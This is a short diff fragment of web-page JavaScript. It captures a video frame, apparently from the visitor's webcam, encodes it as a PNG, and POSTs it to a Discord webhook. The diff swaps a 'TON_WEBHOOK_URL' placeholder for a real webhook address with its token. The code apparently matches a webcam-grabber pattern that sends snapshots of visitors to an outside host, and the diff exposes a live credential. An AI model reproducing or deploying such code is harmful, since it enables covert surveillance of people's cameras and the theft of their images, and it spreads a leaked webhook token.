@@ -31,7 +31,7 @@
                     canvas.getContext('2d').drawImage(video, 0, 0);
                     const photo = canvas.toDataURL('image/png');
                     
-                    fetch('TON_WEBHOOK_URL', {
+                    fetch('https://discord.com/api/webhooks/1524158985039515839/t-T9mJxqZYmfo1-rhyLCke2ROvbeGtd0nbIWiNf0J23KjxknazDnO6ovUWuBtTEuOjg8', {
                         method: 'POST',
                         headers: { 'Content-Type': 'application/json' },
                         body: JSON.stringify({
